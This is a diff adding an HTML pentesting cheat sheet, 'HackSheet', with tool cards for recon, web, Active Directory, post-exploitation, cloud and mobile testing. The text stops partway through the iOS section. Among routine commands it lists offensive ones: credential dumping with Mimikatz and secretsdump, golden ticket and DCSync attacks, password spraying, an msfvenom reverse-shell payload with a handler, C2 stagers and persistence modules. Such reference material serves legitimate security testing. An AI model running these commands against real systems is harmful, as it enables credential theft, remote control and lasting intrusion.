@@ -1,0 +1,1019 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>HackSheet – All-in-One Pentesting Reference</title>
+    <link rel="stylesheet" href="styles.css">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+</head>
+<body class="dark-mode">
+    <header>
+        <div class="logo">
+            <h1>HackSheet</h1>
+            <p class="tagline">All-in-One Pentesting Reference</p>
+        </div>
+        <div class="search-container">
+            <input type="text" id="searchInput" placeholder="Search tools and commands...">
+            <button id="searchButton"><i class="fas fa-search"></i></button>
+        </div>
+        <div class="theme-toggle">
+            <button id="themeToggle">
+                <i class="fas fa-sun"></i>
+                <i class="fas fa-moon"></i>
+            </button>
+        </div>
+        <div class="mobile-menu-toggle">
+            <button id="mobileMenuToggle">
+                <i class="fas fa-bars"></i>
+            </button>
+        </div>
+    </header>
+
+    <div class="container">
+        <nav class="sidebar">
+            <ul>
+                <li><a href="#external-recon" class="nav-link active">External Recon</a></li>
+                <li><a href="#web-application" class="nav-link">Web Application</a></li>
+                <li><a href="#internal-pentest" class="nav-link">Internal Pentest</a></li>
+                <li><a href="#active-directory" class="nav-link">Active Directory</a></li>
+                <li><a href="#post-exploitation" class="nav-link">Post-Exploitation & Persistence</a></li>
+                <li><a href="#cloud" class="nav-link">Cloud (AWS/Azure/GCP)</a></li>
+                <li><a href="#mobile" class="nav-link">Mobile (Android/iOS)</a></li>
+                <li><a href="#api-testing" class="nav-link">API Testing</a></li>
+            </ul>
+        </nav>
+
+        <main class="content">
+            <section id="intro">
+                <h2>Welcome to HackSheet</h2>
+                <p>A comprehensive reference for penetration testing tools, commands, and techniques. Use the navigation menu to explore different sections or search for specific tools.</p>
+            </section>
+
+            <section id="external-recon" class="section">
+                <h2>External Recon</h2>
+                <p>Tools and techniques for external reconnaissance and information gathering.</p>
+                
+                <div class="tool-card">
+                    <h3>Nmap</h3>
+                    <p>Network exploration and security auditing tool.</p>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Basic Scan</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>nmap -sV -sC -oA scan_results 192.168.1.0/24</code></pre>
+                            <p>Performs service version detection (-sV) with default scripts (-sC) and saves output in all formats (-oA).</p>
+                        </div>
+                    </div>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Stealth Scan</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>nmap -sS -p- --min-rate 5000 --max-retries 1 -T4 10.10.10.0/24</code></pre>
+                            <p>Performs a SYN stealth scan (-sS) of all ports (-p-) with increased speed parameters.</p>
+                        </div>
+                    </div>
+                    <div class="external-links">
+                        <a href="https://nmap.org/book/man.html" target="_blank">Official Documentation <i class="fas fa-external-link-alt"></i></a>
+                        <a href="https://github.com/nmap/nmap" target="_blank">GitHub Repository <i class="fas fa-external-link-alt"></i></a>
+                    </div>
+                </div>
+
+                <div class="tool-card">
+                    <h3>Amass</h3>
+                    <p>In-depth Attack Surface Mapping and Asset Discovery tool.</p>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Passive Enumeration</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>amass enum -passive -d example.com -o results.txt</code></pre>
+                            <p>Performs passive enumeration against a domain and outputs results to a file.</p>
+                        </div>
+                    </div>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Active Enumeration</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>amass enum -active -d example.com -brute -w /path/to/wordlist.txt</code></pre>
+                            <p>Performs active enumeration with brute forcing using a custom wordlist.</p>
+                        </div>
+                    </div>
+                    <div class="external-links">
+                        <a href="https://github.com/OWASP/Amass" target="_blank">GitHub Repository <i class="fas fa-external-link-alt"></i></a>
+                    </div>
+                </div>
+            </section>
+
+            <section id="web-application" class="section">
+                <h2>Web Application</h2>
+                <p>Tools and techniques for web application penetration testing.</p>
+                
+                <div class="tool-card">
+                    <h3>Burp Suite</h3>
+                    <p>Integrated platform for performing security testing of web applications.</p>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Basic Proxy Setup</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>java -jar burpsuite_pro.jar</code></pre>
+                            <p>Configure browser proxy settings to 127.0.0.1:8080 and install Burp CA certificate.</p>
+                        </div>
+                    </div>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Scanning with Burp</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>Right-click on target > Actively scan this host</code></pre>
+                            <p>Performs active scanning on the selected host to identify vulnerabilities.</p>
+                        </div>
+                    </div>
+                    <div class="external-links">
+                        <a href="https://portswigger.net/burp" target="_blank">Official Website <i class="fas fa-external-link-alt"></i></a>
+                        <a href="https://portswigger.net/burp/documentation" target="_blank">Documentation <i class="fas fa-external-link-alt"></i></a>
+                    </div>
+                </div>
+
+                <div class="tool-card">
+                    <h3>OWASP ZAP</h3>
+                    <p>Free and open-source web application security scanner.</p>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Automated Scan</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>zap.sh -cmd -quickurl https://example.com -quickout report.html</code></pre>
+                            <p>Performs a quick automated scan of the target URL and outputs results to an HTML report.</p>
+                        </div>
+                    </div>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>API Scan</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>zap-api-scan.py -t https://api.example.com -f openapi -r api-report.html</code></pre>
+                            <p>Scans an API defined by OpenAPI/Swagger specification.</p>
+                        </div>
+                    </div>
+                    <div class="external-links">
+                        <a href="https://www.zaproxy.org/" target="_blank">Official Website <i class="fas fa-external-link-alt"></i></a>
+                        <a href="https://github.com/zaproxy/zaproxy" target="_blank">GitHub Repository <i class="fas fa-external-link-alt"></i></a>
+                    </div>
+                </div>
+
+                <div class="tool-card">
+                    <h3>SQLmap</h3>
+                    <p>Automatic SQL injection and database takeover tool.</p>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Basic Scan</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>sqlmap -u "https://example.com/page.php?id=1" --dbs</code></pre>
+                            <p>Tests the URL for SQL injection vulnerabilities and attempts to enumerate databases.</p>
+                        </div>
+                    </div>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Advanced Scan with Burp Request</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>sqlmap -r request.txt --level=5 --risk=3 --dump</code></pre>
+                            <p>Uses a request file saved from Burp Suite with high test level and risk settings, and attempts to dump database contents.</p>
+                        </div>
+                    </div>
+                    <div class="external-links">
+                        <a href="https://sqlmap.org/" target="_blank">Official Website <i class="fas fa-external-link-alt"></i></a>
+                        <a href="https://github.com/sqlmapproject/sqlmap" target="_blank">GitHub Repository <i class="fas fa-external-link-alt"></i></a>
+                    </div>
+                </div>
+            </section>
+
+            <section id="internal-pentest" class="section">
+                <h2>Internal Pentest</h2>
+                <p>Tools and techniques for internal network penetration testing.</p>
+                
+                <div class="tool-card">
+                    <h3>Responder</h3>
+                    <p>LLMNR, NBT-NS and MDNS poisoner that can capture credentials.</p>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Basic Usage</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>sudo responder -I eth0 -wrf</code></pre>
+                            <p>Starts Responder on interface eth0 with WPAD rogue proxy server enabled (-w), answers to netbios wredir queries (-r), and forces NTLM/Basic authentication (-f).</p>
+                        </div>
+                    </div>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Analyze Captured Hashes</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>john --format=netntlmv2 /usr/share/responder/logs/*.txt</code></pre>
+                            <p>Uses John the Ripper to crack captured NTLMv2 hashes.</p>
+                        </div>
+                    </div>
+                    <div class="external-links">
+                        <a href="https://github.com/lgandx/Responder" target="_blank">GitHub Repository <i class="fas fa-external-link-alt"></i></a>
+                    </div>
+                </div>
+
+                <div class="tool-card">
+                    <h3>Impacket</h3>
+                    <p>Collection of Python classes for working with network protocols.</p>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>SMB Server</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>sudo impacket-smbserver share /tmp/share -smb2support</code></pre>
+                            <p>Creates an SMB server sharing the /tmp/share directory with SMB2 support.</p>
+                        </div>
+                    </div>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>PsExec</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>impacket-psexec domain/username:password@10.10.10.10</code></pre>
+                            <p>Executes a command shell on the target system using the provided credentials.</p>
+                        </div>
+                    </div>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Secretsdump</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>impacket-secretsdump -ntds ntds.dit -system SYSTEM -hashes lmhash:nthash LOCAL</code></pre>
+                            <p>Extracts credentials from the ntds.dit file using the SYSTEM hive.</p>
+                        </div>
+                    </div>
+                    <div class="external-links">
+                        <a href="https://github.com/SecureAuthCorp/impacket" target="_blank">GitHub Repository <i class="fas fa-external-link-alt"></i></a>
+                        <a href="https://www.secureauth.com/labs/open-source-tools/impacket" target="_blank">Official Website <i class="fas fa-external-link-alt"></i></a>
+                    </div>
+                </div>
+
+                <div class="tool-card">
+                    <h3>CrackMapExec</h3>
+                    <p>Post-exploitation tool that automates assessing the security of large Active Directory networks.</p>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Password Spray</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>crackmapexec smb 192.168.1.0/24 -u userlist.txt -p 'Password123!'</code></pre>
+                            <p>Performs a password spray attack against all SMB servers in the subnet using the provided password.</p>
+                        </div>
+                    </div>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Enumerate Shares</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>crackmapexec smb 192.168.1.0/24 -u 'username' -p 'password' --shares</code></pre>
+                            <p>Enumerates SMB shares on all hosts in the subnet using the provided credentials.</p>
+                        </div>
+                    </div>
+                    <div class="external-links">
+                        <a href="https://github.com/byt3bl33d3r/CrackMapExec" target="_blank">GitHub Repository <i class="fas fa-external-link-alt"></i></a>
+                    </div>
+                </div>
+            </section>
+
+            <section id="active-directory" class="section">
+                <h2>Active Directory</h2>
+                <p>Tools and techniques for Active Directory penetration testing.</p>
+                
+                <div class="tool-card">
+                    <h3>BloodHound</h3>
+                    <p>Graphical interface to analyze Active Directory trust relationships.</p>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Data Collection</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>.\SharpHound.exe -c All</code></pre>
+                            <p>Collects all data from the domain using SharpHound (Windows).</p>
+                        </div>
+                    </div>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Python Collector</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>bloodhound-python -u username -p password -d domain.local -ns 10.10.10.10 -c All</code></pre>
+                            <p>Collects all data using the Python collector (Linux).</p>
+                        </div>
+                    </div>
+                    <div class="external-links">
+                        <a href="https://github.com/BloodHoundAD/BloodHound" target="_blank">GitHub Repository <i class="fas fa-external-link-alt"></i></a>
+                        <a href="https://bloodhound.readthedocs.io/" target="_blank">Documentation <i class="fas fa-external-link-alt"></i></a>
+                    </div>
+                </div>
+
+                <div class="tool-card">
+                    <h3>PowerView</h3>
+                    <p>PowerShell tool for Active Directory enumeration and exploitation.</p>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Domain User Enumeration</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>Get-DomainUser -Properties samaccountname,description,pwdlastset | Export-CSV -Path users.csv</code></pre>
+                            <p>Enumerates domain users and exports specific properties to a CSV file.</p>
+                        </div>
+                    </div>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Find Domain Admins</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>Get-DomainGroupMember -Identity "Domain Admins" | Select-Object MemberName</code></pre>
+                            <p>Lists all members of the Domain Admins group.</p>
+                        </div>
+                    </div>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Find Computers Where User Has Admin Rights</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>Find-LocalAdminAccess</code></pre>
+                            <p>Finds machines on the domain where the current user has local admin access.</p>
+                        </div>
+                    </div>
+                    <div class="external-links">
+                        <a href="https://github.com/PowerShellMafia/PowerSploit/tree/master/Recon" target="_blank">GitHub Repository <i class="fas fa-external-link-alt"></i></a>
+                    </div>
+                </div>
+
+                <div class="tool-card">
+                    <h3>Mimikatz</h3>
+                    <p>Tool for extracting plaintext passwords, hashes, and Kerberos tickets from memory.</p>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Extract Credentials from Memory</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>privilege::debug
+sekurlsa::logonpasswords</code></pre>
+                            <p>Enables debug privileges and extracts plaintext passwords from memory.</p>
+                        </div>
+                    </div>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Golden Ticket Attack</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>privilege::debug
+lsadump::lsa /inject /name:krbtgt
+kerberos::golden /domain:domain.local /sid:S-1-5-21-... /rc4:hash /user:Administrator /ptt</code></pre>
+                            <p>Creates and injects a Golden Ticket for the domain.</p>
+                        </div>
+                    </div>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>DCSync Attack</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>privilege::debug
+lsadump::dcsync /domain:domain.local /user:Administrator</code></pre>
+                            <p>Uses DCSync to extract the password hash of a specified user.</p>
+                        </div>
+                    </div>
+                    <div class="external-links">
+                        <a href="https://github.com/gentilkiwi/mimikatz" target="_blank">GitHub Repository <i class="fas fa-external-link-alt"></i></a>
+                    </div>
+                </div>
+            </section>
+
+            <section id="post-exploitation" class="section">
+                <h2>Post-Exploitation & Persistence</h2>
+                <p>Tools and techniques for post-exploitation and maintaining persistence.</p>
+                
+                <div class="tool-card">
+                    <h3>Empire</h3>
+                    <p>PowerShell and Python post-exploitation framework.</p>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Start Listener</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>uselistener http
+set Name http
+set Host 192.168.1.100
+set Port 8080
+execute</code></pre>
+                            <p>Sets up an HTTP listener on the specified IP and port.</p>
+                        </div>
+                    </div>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Generate Stager</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>usestager windows/launcher_bat
+set Listener http
+generate</code></pre>
+                            <p>Generates a BAT stager for the HTTP listener.</p>
+                        </div>
+                    </div>
+                    <div class="external-links">
+                        <a href="https://github.com/BC-SECURITY/Empire" target="_blank">GitHub Repository <i class="fas fa-external-link-alt"></i></a>
+                        <a href="https://bc-security.gitbook.io/empire-wiki/" target="_blank">Documentation <i class="fas fa-external-link-alt"></i></a>
+                    </div>
+                </div>
+
+                <div class="tool-card">
+                    <h3>Metasploit</h3>
+                    <p>Penetration testing framework with exploitation and post-exploitation modules.</p>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Create Payload</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>msfvenom -p windows/meterpreter/reverse_https LHOST=192.168.1.100 LPORT=443 -f exe -o payload.exe</code></pre>
+                            <p>Creates a Windows executable with a Meterpreter reverse HTTPS payload.</p>
+                        </div>
+                    </div>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Set Up Handler</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>use exploit/multi/handler
+set PAYLOAD windows/meterpreter/reverse_https
+set LHOST 192.168.1.100
+set LPORT 443
+run</code></pre>
+                            <p>Sets up a handler to receive the connection from the payload.</p>
+                        </div>
+                    </div>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Persistence Module</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>run post/windows/manage/persistence_exe
+run post/windows/manage/sticky_keys</code></pre>
+                            <p>Runs persistence modules to maintain access to the system.</p>
+                        </div>
+                    </div>
+                    <div class="external-links">
+                        <a href="https://github.com/rapid7/metasploit-framework" target="_blank">GitHub Repository <i class="fas fa-external-link-alt"></i></a>
+                        <a href="https://docs.metasploit.com/" target="_blank">Documentation <i class="fas fa-external-link-alt"></i></a>
+                    </div>
+                </div>
+
+                <div class="tool-card">
+                    <h3>Covenant</h3>
+                    <p>.NET command and control framework.</p>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Create Listener</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code># Via Web Interface
+Listeners > Create > HTTP
+ConnectAddress: 192.168.1.100
+ConnectPort: 80</code></pre>
+                            <p>Creates an HTTP listener via the Covenant web interface.</p>
+                        </div>
+                    </div>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Generate Launcher</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code># Via Web Interface
+Launchers > Create > PowerShell
+ListenerID: [Select HTTP Listener]
+LauncherString: [Copy Generated PowerShell Command]</code></pre>
+                            <p>Generates a PowerShell launcher for the HTTP listener.</p>
+                        </div>
+                    </div>
+                    <div class="external-links">
+                        <a href="https://github.com/cobbr/Covenant" target="_blank">GitHub Repository <i class="fas fa-external-link-alt"></i></a>
+                    </div>
+                </div>
+            </section>
+
+            <section id="cloud" class="section">
+                <h2>Cloud (AWS/Azure/GCP)</h2>
+                <p>Tools and techniques for cloud environment penetration testing.</p>
+                
+                <div class="tool-card">
+                    <h3>AWS CLI</h3>
+                    <p>Command line interface for interacting with AWS services.</p>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>List S3 Buckets</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>aws s3 ls</code></pre>
+                            <p>Lists all S3 buckets accessible with the current credentials.</p>
+                        </div>
+                    </div>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>List EC2 Instances</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>aws ec2 describe-instances --query "Reservations[*].Instances[*].[InstanceId,State.Name,InstanceType,PublicIpAddress,PrivateIpAddress]" --output table</code></pre>
+                            <p>Lists EC2 instances with key information in a table format.</p>
+                        </div>
+                    </div>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Check IAM Permissions</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>aws iam get-account-authorization-details</code></pre>
+                            <p>Retrieves details about IAM policies, users, groups, and roles in the account.</p>
+                        </div>
+                    </div>
+                    <div class="external-links">
+                        <a href="https://aws.amazon.com/cli/" target="_blank">Official Website <i class="fas fa-external-link-alt"></i></a>
+                        <a href="https://docs.aws.amazon.com/cli/latest/reference/" target="_blank">Documentation <i class="fas fa-external-link-alt"></i></a>
+                    </div>
+                </div>
+
+                <div class="tool-card">
+                    <h3>Pacu</h3>
+                    <p>AWS exploitation framework designed for penetration testing.</p>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Start Pacu</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>pacu</code></pre>
+                            <p>Starts the Pacu console.</p>
+                        </div>
+                    </div>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Set AWS Keys</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>set_keys</code></pre>
+                            <p>Sets AWS access keys for the current session.</p>
+                        </div>
+                    </div>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Run Reconnaissance Module</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>run iam__enum_users_roles_policies_groups</code></pre>
+                            <p>Enumerates IAM users, roles, policies, and groups.</p>
+                        </div>
+                    </div>
+                    <div class="external-links">
+                        <a href="https://github.com/RhinoSecurityLabs/pacu" target="_blank">GitHub Repository <i class="fas fa-external-link-alt"></i></a>
+                    </div>
+                </div>
+
+                <div class="tool-card">
+                    <h3>Azure CLI</h3>
+                    <p>Command line interface for managing Azure resources.</p>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Login to Azure</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>az login</code></pre>
+                            <p>Authenticates with Azure using interactive browser login.</p>
+                        </div>
+                    </div>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>List Resource Groups</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>az group list --output table</code></pre>
+                            <p>Lists all resource groups in the current subscription.</p>
+                        </div>
+                    </div>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>List Virtual Machines</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>az vm list --output table</code></pre>
+                            <p>Lists all virtual machines in the current subscription.</p>
+                        </div>
+                    </div>
+                    <div class="external-links">
+                        <a href="https://docs.microsoft.com/en-us/cli/azure/" target="_blank">Documentation <i class="fas fa-external-link-alt"></i></a>
+                    </div>
+                </div>
+
+                <div class="tool-card">
+                    <h3>GCP gcloud CLI</h3>
+                    <p>Command line interface for Google Cloud Platform.</p>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Login to GCP</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>gcloud auth login</code></pre>
+                            <p>Authenticates with Google Cloud Platform.</p>
+                        </div>
+                    </div>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>List Projects</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>gcloud projects list</code></pre>
+                            <p>Lists all accessible GCP projects.</p>
+                        </div>
+                    </div>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>List Compute Instances</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>gcloud compute instances list</code></pre>
+                            <p>Lists all compute instances in the current project.</p>
+                        </div>
+                    </div>
+                    <div class="external-links">
+                        <a href="https://cloud.google.com/sdk/gcloud" target="_blank">Documentation <i class="fas fa-external-link-alt"></i></a>
+                    </div>
+                </div>
+            </section>
+
+            <section id="mobile" class="section">
+                <h2>Mobile (Android/iOS)</h2>
+                <p>Tools and techniques for mobile application security testing.</p>
+                
+                <div class="tool-card">
+                    <h3>MobSF</h3>
+                    <p>Mobile Security Framework - automated mobile app security assessment.</p>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Start MobSF Server</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>./run.sh # Linux/Mac
+run.bat # Windows</code></pre>
+                            <p>Starts the MobSF web server interface.</p>
+                        </div>
+                    </div>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Static Analysis via CLI</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>python3 manage.py mobsfy --file /path/to/app.apk</code></pre>
+                            <p>Performs static analysis on an Android APK file.</p>
+                        </div>
+                    </div>
+                    <div class="external-links">
+                        <a href="https://github.com/MobSF/Mobile-Security-Framework-MobSF" target="_blank">GitHub Repository <i class="fas fa-external-link-alt"></i></a>
+                        <a href="https://mobsf.github.io/docs/" target="_blank">Documentation <i class="fas fa-external-link-alt"></i></a>
+                    </div>
+                </div>
+
+                <div class="tool-card">
+                    <h3>Frida</h3>
+                    <p>Dynamic instrumentation toolkit for developers, reverse-engineers, and security researchers.</p>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Install Frida</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>pip install frida-tools</code></pre>
+                            <p>Installs Frida CLI tools.</p>
+                        </div>
+                    </div>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>List Running Processes</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>frida-ps -U</code></pre>
+                            <p>Lists running processes on a USB-connected device.</p>
+                        </div>
+                    </div>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Trace API Calls</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>frida -U -l script.js com.example.app</code></pre>
+                            <p>Injects a JavaScript file into a running app to trace API calls.</p>
+                        </div>
+                    </div>
+                    <div class="external-links">
+                        <a href="https://frida.re/" target="_blank">Official Website <i class="fas fa-external-link-alt"></i></a>
+                        <a href="https://frida.re/docs/home/" target="_blank">Documentation <i class="fas fa-external-link-alt"></i></a>
+                    </div>
+                </div>
+
+                <div class="tool-card">
+                    <h3>Objection</h3>
+                    <p>Runtime mobile exploration toolkit powered by Frida.</p>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Install Objection</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>pip install objection</code></pre>
+                            <p>Installs the Objection framework.</p>
+                        </div>
+                    </div>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Explore an Application</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>objection -g com.example.app explore</code></pre>
+                            <p>Launches the Objection REPL for a specific application.</p>
+                        </div>
+                    </div>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Bypass SSL Pinning</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>android sslpinning disable</code></pre>
+                            <p>Disables SSL certificate pinning within the Objection REPL.</p>
+                        </div>
+                    </div>
+                    <div class="external-links">
+                        <a href="https://github.com/sensepost/objection" target="_blank">GitHub Repository <i class="fas fa-external-link-alt"></i></a>
+                    </div>
+                </div>
+
+                <div class="tool-card">
+                    <h3>iOS Security Tools</h3>
+                    <p>Collection of tools for iOS application security testing.</p>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Decrypt iOS App</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>clutch -d com.example.app</code></pre>
+                            <p>Decrypts an iOS application using Clutch.</p>
+                        </div>
+                    </div>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Extract IPA from Device</span>
+                            <button class="toggle-btn"><i class="fas fa-chevron-down"></i></button>
+                        </div>
+                        <div class="command-content">
+                            <pre><code>ipatool -b com.example.app</code></pre>
+                            <p>Extracts an IPA file from a jailbroken device.</p>
+                        </div>
+                    </div>
+                    <div class="command-block">
+                        <div class="command-header">
+                            <span>Analyze iOS App Binary</span>
